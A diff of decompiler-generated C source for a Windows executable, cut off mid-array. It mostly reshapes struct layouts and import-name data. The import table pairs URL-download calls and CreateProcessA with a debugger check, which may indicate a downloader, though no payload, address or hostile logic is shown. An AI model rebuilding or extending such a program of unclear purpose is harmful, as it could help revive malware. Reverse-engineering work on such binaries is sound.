@@ -1,160 +1,8 @@
-#define CloseHandle CloseHandle_of_headers
-#define CompareStringW CompareStringW_of_headers
-#define CreateFileA CreateFileA_of_headers
-#define CreateFileW CreateFileW_of_headers
-#define CreateProcessA CreateProcessA_of_headers
-#define DecodePointer DecodePointer_of_headers
-#define EncodePointer EncodePointer_of_headers
-#define EnterCriticalSection EnterCriticalSection_of_headers
-#define ExitProcess ExitProcess_of_headers
-#define FreeEnvironmentStringsW FreeEnvironmentStringsW_of_headers
-#define GetACP GetACP_of_headers
-#define GetCPInfo GetCPInfo_of_headers
-#define GetConsoleCP GetConsoleCP_of_headers
-#define GetConsoleMode GetConsoleMode_of_headers
-#define GetCurrentProcess GetCurrentProcess_of_headers
-#define GetCurrentProcessId GetCurrentProcessId_of_headers
-#define GetCurrentThreadId GetCurrentThreadId_of_headers
-#define GetEnvironmentStringsW GetEnvironmentStringsW_of_headers
-#define GetExitCodeProcess GetExitCodeProcess_of_headers
-#define GetFileAttributesA GetFileAttributesA_of_headers
-#define GetFileType GetFileType_of_headers
-#define GetLastError GetLastError_of_headers
-#define GetModuleFileNameA GetModuleFileNameA_of_headers
-#define GetModuleFileNameW GetModuleFileNameW_of_headers
-#define GetModuleHandleW GetModuleHandleW_of_headers
-#define GetOEMCP GetOEMCP_of_headers
-#define GetProcAddress GetProcAddress_of_headers
-#define GetProcessHeap GetProcessHeap_of_headers
-#define GetStartupInfoW GetStartupInfoW_of_headers
-#define GetStdHandle GetStdHandle_of_headers
-#define GetStringTypeW GetStringTypeW_of_headers
-#define GetSystemTimeAsFileTime GetSystemTimeAsFileTime_of_headers
-#define GetTickCount GetTickCount_of_headers
-#define HeapAlloc HeapAlloc_of_headers
-#define HeapCreate HeapCreate_of_headers
-#define HeapFree HeapFree_of_headers
-#define HeapReAlloc HeapReAlloc_of_headers
-#define HeapSize HeapSize_of_headers
-#define InitializeCriticalSectionAndSpinCount InitializeCriticalSectionAndSpinCount_of_headers
-#define InterlockedDecrement InterlockedDecrement_of_headers
-#define InterlockedIncrement InterlockedIncrement_of_headers
-#define InternetCloseHandle InternetCloseHandle_of_headers
-#define InternetOpenUrlW InternetOpenUrlW_of_headers
-#define InternetOpenW InternetOpenW_of_headers
-#define InternetReadFile InternetReadFile_of_headers
-#define IsDebuggerPresent IsDebuggerPresent_of_headers
-#define IsProcessorFeaturePresent IsProcessorFeaturePresent_of_headers
-#define IsValidCodePage IsValidCodePage_of_headers
-#define LCMapStringW LCMapStringW_of_headers
-#define LeaveCriticalSection LeaveCriticalSection_of_headers
-#define MultiByteToWideChar MultiByteToWideChar_of_headers
-#define OutputDebugStringW OutputDebugStringW_of_headers
-#define QueryPerformanceCounter QueryPerformanceCounter_of_headers
-#define RaiseException RaiseException_of_headers
-#define ReadFile ReadFile_of_headers
-#define RtlUnwind RtlUnwind_of_headers
-#define SetEndOfFile SetEndOfFile_of_headers
-#define SetEnvironmentVariableA SetEnvironmentVariableA_of_headers
-#define SetFilePointer SetFilePointer_of_headers
-#define SetHandleCount SetHandleCount_of_headers
-#define SetLastError SetLastError_of_headers
-#define SetStdHandle SetStdHandle_of_headers
-#define SetUnhandledExceptionFilter SetUnhandledExceptionFilter_of_headers
-#define Sleep Sleep_of_headers
-#define TerminateProcess TerminateProcess_of_headers
-#define TlsAlloc TlsAlloc_of_headers
-#define TlsGetValue TlsGetValue_of_headers
-#define TlsSetValue TlsSetValue_of_headers
-#define UnhandledExceptionFilter UnhandledExceptionFilter_of_headers
-#define WS2_32_115 WS2_32_115_of_headers
-#define WS2_32_12 WS2_32_12_of_headers
-#define WS2_32_52 WS2_32_52_of_headers
-#define WaitForSingleObject WaitForSingleObject_of_headers
-#define WideCharToMultiByte WideCharToMultiByte_of_headers
-#define WriteConsoleW WriteConsoleW_of_headers
-#define WriteFile WriteFile_of_headers
 #include <intrin.h>
 #include <stdarg.h>
 #include <stdbool.h>
 #include <stdint.h>
 
-#undef CloseHandle
-#undef CompareStringW
-#undef CreateFileA
-#undef CreateFileW
-#undef CreateProcessA
-#undef DecodePointer
-#undef EncodePointer
-#undef EnterCriticalSection
-#undef ExitProcess
-#undef FreeEnvironmentStringsW
-#undef GetACP
-#undef GetCPInfo
-#undef GetConsoleCP
-#undef GetConsoleMode
-#undef GetCurrentProcess
-#undef GetCurrentProcessId
-#undef GetCurrentThreadId
-#undef GetEnvironmentStringsW
-#undef GetExitCodeProcess
-#undef GetFileAttributesA
-#undef GetFileType
-#undef GetLastError
-#undef GetModuleFileNameA
-#undef GetModuleFileNameW
-#undef GetModuleHandleW
-#undef GetOEMCP
-#undef GetProcAddress
-#undef GetProcessHeap
-#undef GetStartupInfoW
-#undef GetStdHandle
-#undef GetStringTypeW
-#undef GetSystemTimeAsFileTime
-#undef GetTickCount
-#undef HeapAlloc
-#undef HeapCreate
-#undef HeapFree
-#undef HeapReAlloc
-#undef HeapSize
-#undef InitializeCriticalSectionAndSpinCount
-#undef InterlockedDecrement
-#undef InterlockedIncrement
-#undef InternetCloseHandle
-#undef InternetOpenUrlW
-#undef InternetOpenW
-#undef InternetReadFile
-#undef IsDebuggerPresent
-#undef IsProcessorFeaturePresent
-#undef IsValidCodePage
-#undef LCMapStringW
-#undef LeaveCriticalSection
-#undef MultiByteToWideChar
-#undef OutputDebugStringW
-#undef QueryPerformanceCounter
-#undef RaiseException
-#undef ReadFile
-#undef RtlUnwind
-#undef SetEndOfFile
-#undef SetEnvironmentVariableA
-#undef SetFilePointer
-#undef SetHandleCount
-#undef SetLastError
-#undef SetStdHandle
-#undef SetUnhandledExceptionFilter
-#undef Sleep
-#undef TerminateProcess
-#undef TlsAlloc
-#undef TlsGetValue
-#undef TlsSetValue
-#undef UnhandledExceptionFilter
-#undef WS2_32_115
-#undef WS2_32_12
-#undef WS2_32_52
-#undef WaitForSingleObject
-#undef WideCharToMultiByte
-#undef WriteConsoleW
-#undef WriteFile
 typedef uint8_t _BYTE;
 typedef uint16_t _WORD;
 typedef uint32_t _DWORD;
@@ -765,11 +613,7 @@ struct data_4103bc { // next to each other, as in the program
   unsigned __int8 byte_4103d0[12]; // its end is not proven
   void *more_4103dc[1];
   void *off_4103e0[1]; // its end is not proven
-  unsigned __int8 more_4103e4[4];
-  void *more_4103e8[1];
-  unsigned __int8 more_4103ec[20];
-  void *more_410400[1];
-  unsigned __int8 more_410404[12];
+  void *more_4103e4[11];
 };
 extern struct data_4103bc data_4103bc;
 #define byte_4103bc data_4103bc.byte_4103bc
@@ -777,92 +621,9 @@ extern struct data_4103bc data_4103bc;
 #define off_4103e0 data_4103bc.off_4103e0
 struct data_410420 { // next to each other, as in the program
   unsigned __int8 byte_410420[40];
-  void *more_410448[1];
-  unsigned __int8 more_41044c[28];
-  void *more_410468[1];
-  unsigned __int8 more_41046c[28];
-  void *more_410488[1];
-  unsigned __int8 more_41048c[28];
-  void *more_4104a8[1];
+  void *more_410448[25];
   unsigned __int8 byte_4104ac[4]; // its end is not proven
-  void *more_4104b0[1];
-  unsigned __int8 more_4104b4[4];
-  void *more_4104b8[1];
-  unsigned __int8 more_4104bc[4];
-  void *more_4104c0[2];
-  unsigned __int8 more_4104c8[4];
-  void *more_4104cc[1];
-  unsigned __int8 more_4104d0[16];
-  void *more_4104e0[1];
-  unsigned __int8 more_4104e4[4];
-  void *more_4104e8[1];
-  unsigned __int8 more_4104ec[16];
-  void *more_4104fc[1];
-  unsigned __int8 more_410500[20];
-  void *more_410514[2];
-  unsigned __int8 more_41051c[28];
-  void *more_410538[1];
-  unsigned __int8 more_41053c[28];
-  void *more_410558[1];
-  unsigned __int8 more_41055c[28];
-  void *more_410578[1];
-  unsigned __int8 more_41057c[28];
-  void *more_410598[1];
-  unsigned __int8 more_41059c[28];
-  void *more_4105b8[1];
-  unsigned __int8 more_4105bc[8];
-  void *more_4105c4[1];
-  unsigned __int8 more_4105c8[24];
-  void *more_4105e0[1];
-  unsigned __int8 more_4105e4[28];
-  void *more_410600[1];
-  unsigned __int8 more_410604[28];
-  void *more_410620[1];
-  unsigned __int8 more_410624[28];
-  void *more_410640[1];
-  unsigned __int8 more_410644[28];
-  void *more_410660[1];
-  unsigned __int8 more_410664[28];
-  void *more_410680[1];
-  unsigned __int8 more_410684[8];
-  void *more_41068c[1];
-  unsigned __int8 more_410690[24];
-  void *more_4106a8[1];
-  unsigned __int8 more_4106ac[8];
-  void *more_4106b4[1];
-  unsigned __int8 more_4106b8[24];
-  void *more_4106d0[1];
-  unsigned __int8 more_4106d4[24];
-  void *more_4106ec[2];
-  unsigned __int8 more_4106f4[28];
-  void *more_410710[1];
-  unsigned __int8 more_410714[24];
-  void *more_41072c[2];
-  unsigned __int8 more_410734[28];
-  void *more_410750[1];
-  unsigned __int8 more_410754[28];
-  void *more_410770[1];
-  unsigned __int8 more_410774[28];
-  void *more_410790[1];
-  unsigned __int8 more_410794[28];
-  void *more_4107b0[1];
-  unsigned __int8 more_4107b4[28];
-  void *more_4107d0[1];
-  unsigned __int8 more_4107d4[28];
-  void *more_4107f0[1];
-  unsigned __int8 more_4107f4[28];
-  void *more_410810[1];
-  unsigned __int8 more_410814[28];
-  void *more_410830[1];
-  unsigned __int8 more_410834[8];
-  void *more_41083c[1];
-  unsigned __int8 more_410840[24];
-  void *more_410858[1];
-  unsigned __int8 more_41085c[28];
-  void *more_410878[1];
-  unsigned __int8 more_41087c[24];
-  void *more_410894[2];
-  unsigned __int8 more_41089c[2404];
+  void *more_4104b0[852];
 };
 extern struct data_410420 data_410420;
 #define byte_410420 data_410420.byte_410420
@@ -925,19 +686,7 @@ struct data_412478 { // next to each other, as in the program
   void *more_412ca8[43];
   unsigned __int8 more_412d54[4];
   unsigned __int8 byte_412d58[88]; // its end is not proven
-  void *more_412db0[1];
-  unsigned __int8 more_412db4[12];
-  void *more_412dc0[1];
-  unsigned __int8 more_412dc4[12];
-  void *more_412dd0[1];
-  unsigned __int8 more_412dd4[12];
-  void *more_412de0[1];
-  unsigned __int8 more_412de4[12];
-  void *more_412df0[1];
-  unsigned __int8 more_412df4[32];
-  void *more_412e14[1];
-  unsigned __int8 more_412e18[8];
-  void *more_412e20[4];
+  void *more_412db0[32];
   int dword_412e30;
   void *off_412e34[2];
   unsigned __int8 more_412e3c[8];
@@ -1290,13 +1039,55 @@ struct data_40ed1c data_40ed1c = {
   0, 0, 0, 0, 0, 0, 142, 0, 0, 192, 8, 0, 0, 0, 0, 0, 0, 0, 143, 0, 0, 192, 8, 0, 0, 0, 0, 0, 0, 0, 144, 0, 0, 192, 8, 0, 0, 0, 0, 0, 0, 0, 
   145, 0, 0, 192, 8, 0, 0, 0, 0, 0, 0, 0, 146, 0, 0, 192, 8, 0, 0, 0, 0, 0, 0, 0, 147, 0, 0, 192, 8, 0, 0, 0, 0, 0, 0, 0, 180, 2, 0, 192, 8, 0, 
   0, 0, 0, 0, 0, 0, 181, 2, 0, 192, 8, 0, 0, 0, 0, 0, 0, 0, 3, 0, 0, 0, 9, 0, 0, 0, 144, 0, 0, 0, 12},
-  {75, 0, 69, 0, 82, 0, 78, 0, 69, 0, 76, 0, 51, 0, 50, 0, 46, 0, 68, 0, 76, 0, 76, 0, 0, 0, 0, 0, 70, 108, 115, 70, 114, 101, 101, 0, 70, 108, 
-  115, 83, 101, 116, 86, 97, 108, 117, 101, 0, 70, 108, 115, 71, 101, 116, 86, 97, 108, 117, 101, 0, 70, 108, 115, 65, 108, 108, 111, 99, 0, 0, 
-  0, 0, 71, 101, 116, 80, 114, 111, 99, 101, 115, 115, 87, 105, 110, 100, 111, 119, 83, 116, 97, 116, 105, 111, 110, 0, 71, 101, 116, 85, 115, 
-  101, 114, 79, 98, 106, 101, 99, 116, 73, 110, 102, 111, 114, 109, 97, 116, 105, 111, 110, 87, 0, 0, 0, 71, 101, 116, 76, 97, 115, 116, 65, 
-  99, 116, 105, 118, 101, 80, 111, 112, 117, 112, 0, 0, 71, 101, 116, 65, 99, 116, 105, 118, 101, 87, 105, 110, 100, 111, 119, 0, 77, 101, 115, 
-  115, 97, 103, 101, 66, 111, 120, 87, 0, 85, 0, 83, 0, 69, 0, 82, 0, 51, 0, 50, 0, 46, 0, 68, 0, 76, 0, 76, 0, 0, 0, 0, 0, 61, 0, 0, 0, 83, 
-  121, 115, 116, 101, 109, 82, 111, 111, 116},
+  "K\000"
+  "E\000"
+  "R\000"
+  "N\000"
+  "E\000"
+  "L\000"
+  "3\000"
+  "2\000"
+  ".\000"
+  "D\000"
+  "L\000"
+  "L\000"
+  "\000"
+  "\000"
+  "\000"
+  "\000"
+  "FlsFree\000"
+  "FlsSetValue\000"
+  "FlsGetValue\000"
+  "FlsAlloc\000"
+  "\000"
+  "\000"
+  "\000"
+  "GetProcessWindowStation\000"
+  "GetUserObjectInformationW\000"
+  "\000"
+  "\000"
+  "GetLastActivePopup\000"
+  "\000"
+  "GetActiveWindow\000"
+  "MessageBoxW\000"
+  "U\000"
+  "S\000"
+  "E\000"
+  "R\000"
+  "3\000"
+  "2\000"
+  ".\000"
+  "D\000"
+  "L\000"
+  "L\000"
+  "\000"
+  "\000"
+  "\000"
+  "\000"
+  "=\000"
+  "\000"
+  "\000"
+  "SystemRoot",
   {72, 0, 72, 0, 58, 0, 109, 0, 109, 0, 58, 0, 115, 0, 115},
   {100, 0, 100, 0, 100, 0, 100, 0, 44, 0, 32, 0, 77, 0, 77, 0, 77, 0, 77, 0, 32, 0, 100, 0, 100, 0, 44, 0, 32, 0, 121, 0, 121, 0, 121, 0, 121},
   {77, 0, 77, 0, 47, 0, 100, 0, 100, 0, 47, 0, 121, 0, 121},
@@ -1404,164 +1195,132 @@ struct data_4103bc data_4103bc = {
   {0, 0, 0, 0, 0, 0, 0, 0, 1},
   {(void *)&off_4103e0},
   {(char *)&off_4103e0 + 8},
-  {0},
-  {(void *)&off_412510},
-  {0, 0, 0, 0, 0, 0, 0, 0, 255, 255, 255, 255, 0, 0, 0, 0, 64},
-  {(void *)&byte_4103d0},
+  {0, (void *)&off_412510, 0, 0, (void *)0xffffffffULL, 0, (void *)0x40ULL, (void *)&byte_4103d0},
 };
 __declspec(align(16)) struct data_410420 data_410420 = {
   {0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 254, 255, 255, 255, 0, 0, 0, 0, 212, 255, 255, 255, 0, 0, 0, 0, 254, 255, 255, 255},
-  {(void *)sub_401fe8},
-  {0, 0, 0, 0, 254, 255, 255, 255, 0, 0, 0, 0, 212, 255, 255, 255, 0, 0, 0, 0, 254, 255, 255, 255},
-  {(void *)sub_4020c3},
-  {0, 0, 0, 0, 254, 255, 255, 255, 0, 0, 0, 0, 212, 255, 255, 255, 0, 0, 0, 0, 254, 255, 255, 255},
-  {(void *)sub_4022b6},
-  {0, 0, 0, 0, 254, 255, 255, 255, 0, 0, 0, 0, 212, 255, 255, 255, 0, 0, 0, 0, 254, 255, 255, 255},
-  {(void *)sub_402645},
+  {(void *)sub_401fe8, 0, (void *)0xfffffffeULL, 0, (void *)0xffffffd4ULL, 0, (void *)0xfffffffeULL, 0, (void *)sub_4020c3, 0, 
+  (void *)0xfffffffeULL, 0, (void *)0xffffffd4ULL, 0, (void *)0xfffffffeULL, 0, (void *)sub_4022b6, 0, (void *)0xfffffffeULL, 0, 
+  (void *)0xffffffd4ULL, 0, (void *)0xfffffffeULL, 0, (void *)sub_402645},
   {0},
-  {(void *)sub_4026a1},
-  {0},
-  {(char *)&byte_4104ac + 16},
-  {2},
-  {(char *)&byte_4104ac + 28, (char *)&byte_4104ac + 56},
-  {0},
-  {(void *)&off_412000},
-  {0, 0, 0, 0, 255, 255, 255, 255, 0, 0, 0, 0, 12},
-  {(void *)sub_4026d3},
-  {0},
-  {(void *)&off_41201c},
-  {0, 0, 0, 0, 255, 255, 255, 255, 0, 0, 0, 0, 12},
-  {(void *)sub_406d57},
-  {254, 255, 255, 255, 0, 0, 0, 0, 204, 255, 255, 255, 0, 0, 0, 0, 254, 255, 255, 255},
-  {(void *)sub_4028bc, (void *)sub_4028d0},
-  {0, 0, 0, 0, 254, 255, 255, 255, 0, 0, 0, 0, 192, 255, 255, 255, 0, 0, 0, 0, 254, 255, 255, 255},
-  {(void *)sub_402c78},
-  {0, 0, 0, 0, 254, 255, 255, 255, 0, 0, 0, 0, 212, 255, 255, 255, 0, 0, 0, 0, 254, 255, 255, 255},
-  {(void *)sub_40392d},
-  {0, 0, 0, 0, 254, 255, 255, 255, 0, 0, 0, 0, 208, 255, 255, 255, 0, 0, 0, 0, 254, 255, 255, 255},
-  {(void *)sub_404e4d},
-  {0, 0, 0, 0, 254, 255, 255, 255, 0, 0, 0, 0, 208, 255, 255, 255, 0, 0, 0, 0, 254, 255, 255, 255},
-  {(void *)sub_4058dc},
-  {0, 0, 0, 0, 254, 255, 255, 255, 0, 0, 0, 0, 204, 255, 255, 255, 0, 0, 0, 0, 254, 255, 255, 255},
-  {(void *)sub_405a8e},
-  {0},
-  {(void *)sub_405a5a},
-  {254, 255, 255, 255, 0, 0, 0, 0, 180, 255, 255, 255, 0, 0, 0, 0, 254, 255, 255, 255},
-  {(void *)sub_40607f},
-  {0, 0, 0, 0, 254, 255, 255, 255, 0, 0, 0, 0, 216, 255, 255, 255, 0, 0, 0, 0, 254, 255, 255, 255},
-  {(void *)sub_406528},
-  {0, 0, 0, 0, 254, 255, 255, 255, 0, 0, 0, 0, 212, 255, 255, 255, 0, 0, 0, 0, 254, 255, 255, 255},
-  {(void *)sub_406569},
-  {0, 0, 0, 0, 254, 255, 255, 255, 0, 0, 0, 0, 208, 255, 255, 255, 0, 0, 0, 0, 254, 255, 255, 255},
-  {(void *)sub_406bbe},
-  {0, 0, 0, 0, 254, 255, 255, 255, 0, 0, 0, 0, 212, 255, 255, 255, 0, 0, 0, 0, 254, 255, 255, 255},
-  {(void *)sub_406eca},
-  {0, 0, 0, 0, 254, 255, 255, 255, 0, 0, 0, 0, 216, 255, 255, 255, 0, 0, 0, 0, 254, 255, 255, 255},
-  {(void *)sub_407845},
-  {254, 255, 255, 255},
-  {(void *)sub_407854},
-  {254, 255, 255, 255, 0, 0, 0, 0, 216, 255, 255, 255, 0, 0, 0, 0, 254, 255, 255, 255},
-  {(void *)sub_407a07},
-  {254, 255, 255, 255},
-  {(void *)sub_407a13},
-  {254, 255, 255, 255, 0, 0, 0, 0, 212, 255, 255, 255, 0, 0, 0, 0, 254, 255, 255, 255},
-  {(void *)sub_407dae},
-  {0, 0, 0, 0, 254, 255, 255, 255, 0, 0, 0, 0, 216, 255, 255, 255, 0, 0, 0, 0, 254, 255, 255, 255},
-  {(void *)sub_407e0a, (void *)sub_407e0e},
-  {0, 0, 0, 0, 254, 255, 255, 255, 0, 0, 0, 0, 192, 255, 255, 255, 0, 0, 0, 0, 254, 255, 255, 255},
-  {(void *)sub_407ff7},
-  {0, 0, 0, 0, 254, 255, 255, 255, 0, 0, 0, 0, 216, 255, 255, 255, 0, 0, 0, 0, 254, 255, 255, 255},
-  {(void *)sub_40819b, (void *)sub_4081ae},
-  {0, 0, 0, 0, 254, 255, 255, 255, 0, 0, 0, 0, 208, 255, 255, 255, 0, 0, 0, 0, 254, 255, 255, 255},
-  {(void *)sub_4091e2},
-  {0, 0, 0, 0, 254, 255, 255, 255, 0, 0, 0, 0, 212, 255, 255, 255, 0, 0, 0, 0, 254, 255, 255, 255},
-  {(void *)sub_4094fc},
-  {0, 0, 0, 0, 254, 255, 255, 255, 0, 0, 0, 0, 204, 255, 255, 255, 0, 0, 0, 0, 254, 255, 255, 255},
-  {(void *)sub_4098ce},
-  {0, 0, 0, 0, 254, 255, 255, 255, 0, 0, 0, 0, 212, 255, 255, 255, 0, 0, 0, 0, 254, 255, 255, 255},
-  {(void *)sub_409c52},
-  {0, 0, 0, 0, 254, 255, 255, 255, 0, 0, 0, 0, 204, 255, 255, 255, 0, 0, 0, 0, 254, 255, 255, 255},
-  {(void *)sub_40a67a},
-  {0, 0, 0, 0, 254, 255, 255, 255, 0, 0, 0, 0, 204, 255, 255, 255, 0, 0, 0, 0, 254, 255, 255, 255},
-  {(void *)sub_40acfc},
-  {0, 0, 0, 0, 254, 255, 255, 255, 0, 0, 0, 0, 212, 255, 255, 255, 0, 0, 0, 0, 254, 255, 255, 255},
-  {(void *)sub_40b0fc},
-  {0, 0, 0, 0, 254, 255, 255, 255, 0, 0, 0, 0, 200, 255, 255, 255, 0, 0, 0, 0, 254, 255, 255, 255},
-  {(void *)sub_40b2c1},
-  {0},
-  {(void *)sub_40b1fd},
-  {254, 255, 255, 255, 0, 0, 0, 0, 208, 255, 255, 255, 0, 0, 0, 0, 254, 255, 255, 255},
-  {(void *)sub_40b398},
-  {0, 0, 0, 0, 254, 255, 255, 255, 0, 0, 0, 0, 212, 255, 255, 255, 0, 0, 0, 0, 254, 255, 255, 255},
-  {(void *)sub_40b795},
-  {0, 0, 0, 0, 254, 255, 255, 255, 0, 0, 0, 0, 208, 255, 255, 255, 0, 0, 0, 0, 254, 255, 255, 255},
-  {(void *)sub_401229, (void *)sub_40122f},
-  {52, 10, 1, 0, 0, 0, 0, 0, 0, 0, 0, 0, 68, 10, 1, 0, 72, 225, 0, 0, 32, 10, 1, 0, 0, 0, 0, 0, 0, 0, 0, 0, 158, 10, 1, 0, 52, 225, 0, 0, 236, 
-  8, 1, 0, 0, 0, 0, 0, 0, 0, 0, 0, 2, 11, 1, 0, 0, 224, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 154, 13, 1, 0, 48, 
-  16, 1, 0, 36, 16, 1, 0, 18, 16, 1, 0, 2, 16, 1, 0, 240, 15, 1, 0, 170, 10, 1, 0, 184, 10, 1, 0, 206, 10, 1, 0, 222, 10, 1, 0, 238, 10, 1, 0, 
-  16, 11, 1, 0, 28, 11, 1, 0, 54, 11, 1, 0, 72, 11, 1, 0, 94, 11, 1, 0, 114, 11, 1, 0, 134, 11, 1, 0, 162, 11, 1, 0, 192, 11, 1, 0, 210, 11, 1, 
-  0, 230, 11, 1, 0, 246, 11, 1, 0, 2, 12, 1, 0, 18, 12, 1, 0, 40, 12, 1, 0, 54, 12, 1, 0, 70, 12, 1, 0, 82, 12, 1, 0, 104, 12, 1, 0, 128, 12, 
-  1, 0, 152, 12, 1, 0, 192, 12, 1, 0, 204, 12, 1, 0, 226, 12, 1, 0, 242, 12, 1, 0, 4, 13, 1, 0, 30, 13, 1, 0, 44, 13, 1, 0, 62, 13, 1, 0, 84, 
-  13, 1, 0, 110, 13, 1, 0, 136, 13, 1, 0, 168, 13, 1, 0, 186, 13, 1, 0, 210, 13, 1, 0, 222, 13, 1, 0, 236, 13, 1, 0, 250, 13, 1, 0, 4, 14, 1, 
-  0, 28, 14, 1, 0, 50, 14, 1, 0, 74, 14, 1, 0, 100, 14, 1, 0, 116, 14, 1, 0, 138, 14, 1, 0, 154, 14, 1, 0, 162, 14, 1, 0, 184, 14, 1, 0, 206, 
-  14, 1, 0, 224, 14, 1, 0, 236, 14, 1, 0, 246, 14, 1, 0, 2, 15, 1, 0, 20, 15, 1, 0, 34, 15, 1, 0, 52, 15, 1, 0, 68, 15, 1, 0, 90, 15, 1, 0, 
-  106, 15, 1, 0, 126, 15, 1, 0, 154, 15, 1, 0, 166, 15, 1, 0, 180, 15, 1, 0, 198, 15, 1, 0, 224, 15, 1, 0, 0, 0, 0, 0, 136, 10, 1, 0, 116, 10, 
-  1, 0, 96, 10, 1, 0, 80, 10, 1, 0, 0, 0, 0, 0, 12, 0, 0, 128, 115, 0, 0, 128, 52, 0, 0, 128, 0, 0, 0, 0, 87, 83, 50, 95, 51, 50, 46, 100, 108, 
-  108, 0, 0, 154, 0, 73, 110, 116, 101, 114, 110, 101, 116, 79, 112, 101, 110, 87, 0, 153, 0, 73, 110, 116, 101, 114, 110, 101, 116, 79, 112, 
-  101, 110, 85, 114, 108, 87, 0, 0, 159, 0, 73, 110, 116, 101, 114, 110, 101, 116, 82, 101, 97, 100, 70, 105, 108, 101, 0, 0, 107, 0, 73, 110, 
-  116, 101, 114, 110, 101, 116, 67, 108, 111, 115, 101, 72, 97, 110, 100, 108, 101, 0, 87, 73, 78, 73, 78, 69, 84, 46, 100, 108, 108, 0, 25, 1, 
-  69, 120, 105, 116, 80, 114, 111, 99, 101, 115, 115, 0, 138, 3, 79, 117, 116, 112, 117, 116, 68, 101, 98, 117, 103, 83, 116, 114, 105, 110, 
-  103, 87, 0, 0, 2, 2, 71, 101, 116, 76, 97, 115, 116, 69, 114, 114, 111, 114, 0, 0, 115, 4, 83, 101, 116, 76, 97, 115, 116, 69, 114, 114, 111, 
-  114, 0, 0, 0, 3, 73, 115, 68, 101, 98, 117, 103, 103, 101, 114, 80, 114, 101, 115, 101, 110, 116, 0, 75, 69, 82, 78, 69, 76, 51, 50, 46, 100, 
-  108, 108, 0, 0, 203, 2, 72, 101, 97, 112, 65, 108, 108, 111, 99, 0, 121, 2, 71, 101, 116, 83, 121, 115, 116, 101, 109, 84, 105, 109, 101, 65, 
-  115, 70, 105, 108, 101, 84, 105, 109, 101, 0, 134, 1, 71, 101, 116, 67, 111, 109, 109, 97, 110, 100, 76, 105, 110, 101, 65, 0, 211, 2, 72, 
-  101, 97, 112, 83, 101, 116, 73, 110, 102, 111, 114, 109, 97, 116, 105, 111, 110, 0, 0, 192, 4, 84, 101, 114, 109, 105, 110, 97, 116, 101, 80, 
-  114, 111, 99, 101, 115, 115, 0, 0, 192, 1, 71, 101, 116, 67, 117, 114, 114, 101, 110, 116, 80, 114, 111, 99, 101, 115, 115, 0, 211, 4, 85, 
-  110, 104, 97, 110, 100, 108, 101, 100, 69, 120, 99, 101, 112, 116, 105, 111, 110, 70, 105, 108, 116, 101, 114, 0, 0, 165, 4, 83, 101, 116, 
-  85, 110, 104, 97, 110, 100, 108, 101, 100, 69, 120, 99, 101, 112, 116, 105, 111, 110, 70, 105, 108, 116, 101, 114, 0, 69, 2, 71, 101, 116, 
-  80, 114, 111, 99, 65, 100, 100, 114, 101, 115, 115, 0, 0, 24, 2, 71, 101, 116, 77, 111, 100, 117, 108, 101, 72, 97, 110, 100, 108, 101, 87, 
-  0, 0, 202, 0, 68, 101, 99, 111, 100, 101, 80, 111, 105, 110, 116, 101, 114, 0, 37, 5, 87, 114, 105, 116, 101, 70, 105, 108, 101, 0, 100, 2, 
-  71, 101, 116, 83, 116, 100, 72, 97, 110, 100, 108, 101, 0, 0, 20, 2, 71, 101, 116, 77, 111, 100, 117, 108, 101, 70, 105, 108, 101, 78, 97, 
-  109, 101, 87, 0, 0, 205, 2, 72, 101, 97, 112, 67, 114, 101, 97, 116, 101, 0, 0, 234, 0, 69, 110, 99, 111, 100, 101, 80, 111, 105, 110, 116, 
-  101, 114, 0, 207, 2, 72, 101, 97, 112, 70, 114, 101, 101, 0, 0, 229, 1, 71, 101, 116, 70, 105, 108, 101, 65, 116, 116, 114, 105, 98, 117, 
-  116, 101, 115, 65, 0, 0, 238, 0, 69, 110, 116, 101, 114, 67, 114, 105, 116, 105, 99, 97, 108, 83, 101, 99, 116, 105, 111, 110, 0, 0, 57, 3, 
-  76, 101, 97, 118, 101, 67, 114, 105, 116, 105, 99, 97, 108, 83, 101, 99, 116, 105, 111, 110, 0, 0, 227, 2, 73, 110, 105, 116, 105, 97, 108, 
-  105, 122, 101, 67, 114, 105, 116, 105, 99, 97, 108, 83, 101, 99, 116, 105, 111, 110, 65, 110, 100, 83, 112, 105, 110, 67, 111, 117, 110, 116, 
-  0, 24, 4, 82, 116, 108, 85, 110, 119, 105, 110, 100, 0, 17, 5, 87, 105, 100, 101, 67, 104, 97, 114, 84, 111, 77, 117, 108, 116, 105, 66, 121, 
-  116, 101, 0, 154, 1, 71, 101, 116, 67, 111, 110, 115, 111, 108, 101, 67, 80, 0, 0, 172, 1, 71, 101, 116, 67, 111, 110, 115, 111, 108, 101, 
-  77, 111, 100, 101, 0, 0, 152, 2, 71, 101, 116, 84, 105, 109, 101, 90, 111, 110, 101, 73, 110, 102, 111, 114, 109, 97, 116, 105, 111, 110, 0, 
-  0, 82, 0, 67, 108, 111, 115, 101, 72, 97, 110, 100, 108, 101, 0, 177, 3, 82, 97, 105, 115, 101, 69, 120, 99, 101, 112, 116, 105, 111, 110, 0, 
-  0, 19, 2, 71, 101, 116, 77, 111, 100, 117, 108, 101, 70, 105, 108, 101, 78, 97, 109, 101, 65, 0, 0, 97, 1, 70, 114, 101, 101, 69, 110, 118, 
-  105, 114, 111, 110, 109, 101, 110, 116, 83, 116, 114, 105, 110, 103, 115, 87, 0, 218, 1, 71, 101, 116, 69, 110, 118, 105, 114, 111, 110, 109, 
-  101, 110, 116, 83, 116, 114, 105, 110, 103, 115, 87, 0, 0, 111, 4, 83, 101, 116, 72, 97, 110, 100, 108, 101, 67, 111, 117, 110, 116, 0, 0, 
-  243, 1, 71, 101, 116, 70, 105, 108, 101, 84, 121, 112, 101, 0, 99, 2, 71, 101, 116, 83, 116, 97, 114, 116, 117, 112, 73, 110, 102, 111, 87, 
-  0, 209, 0, 68, 101, 108, 101, 116, 101, 67, 114, 105, 116, 105, 99, 97, 108, 83, 101, 99, 116, 105, 111, 110, 0, 197, 4, 84, 108, 115, 65, 
-  108, 108, 111, 99, 0, 0, 199, 4, 84, 108, 115, 71, 101, 116, 86, 97, 108, 117, 101, 0, 200, 4, 84, 108, 115, 83, 101, 116, 86, 97, 108, 117, 
-  101, 0, 198, 4, 84, 108, 115, 70, 114, 101, 101, 0, 239, 2, 73, 110, 116, 101, 114, 108, 111, 99, 107, 101, 100, 73, 110, 99, 114, 101, 109, 
